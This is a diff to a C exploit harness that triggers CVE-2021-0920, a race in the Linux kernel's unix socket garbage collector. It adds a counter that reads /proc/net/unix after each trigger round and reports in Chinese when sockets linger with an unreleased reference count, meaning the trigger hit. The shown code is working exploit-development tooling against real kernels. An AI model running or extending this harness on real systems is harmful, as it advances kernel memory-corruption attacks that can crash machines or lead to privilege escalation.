@@ -3,6 +3,7 @@
 #include <sys/socket.h>
 #include <sys/resource.h>
 #include <sys/stat.h>
+#include <fcntl.h>
 
 static int sv[2];
 static pthread_mutex_t m_recvmsg = PTHREAD_MUTEX_INITIALIZER;
@@ -40,6 +41,19 @@ static void pin_cpu(int core) {
     CPU_ZERO(&mask);
     CPU_SET(core, &mask);
     sched_setaffinity(0, sizeof(mask), &mask);
+}
+
+static int unix_count(void) {
+    int fd = open("/proc/net/unix", O_RDONLY);
+    if (fd < 0) return -1;
+    char buf[4096];
+    int lines = 0;
+    ssize_t n;
+    while ((n = read(fd, buf, sizeof(buf))) > 0) {
+        for (ssize_t i = 0; i < n; i++) if (buf[i] == '\n') lines++;
+    }
+    close(fd);
+    return lines;
 }
 
 static void probe_fd(int fd) {
@@ -171,12 +185,20 @@ static int gc_body(int argc, char **argv) {
     char env[256];
     env_line(env, sizeof(env));
     out_printf("=== CVE-2021-0920 unix_gc 触发 rounds=%d chains=%d ===\n%s\n", rounds, g_chains, env);
+    int base = unix_count();
+    out_printf("  baseline unix sockets=%d\n", base);
+    int leaked_rounds = 0;
     for (int i = 0; i < rounds; i++) {
         int r = round_once();
         out_printf("  round=%d ret=%d victim=%d\n", i, r, g_victim);
         if (g_victim > 0) probe_fd(g_victim);
+        usleep(300000);
+        int now = unix_count();
+        int d = (base > 0 && now > 0) ? now - base : -1;
+        out_printf("  after round=%d unix sockets=%d delta=%d\n", i, now, d);
+        if (d > 2) { leaked_rounds++; out_printf("  !!! 命中：关闭后 socket 仍残留 %d 个（引用计数没归零）\n", d); }
     }
-    out_printf("完成 进程仍存活\n");
+    out_printf("完成 rounds=%d 泄漏轮=%d 进程仍存活\n", rounds, leaked_rounds);
     return 0;
 }
 
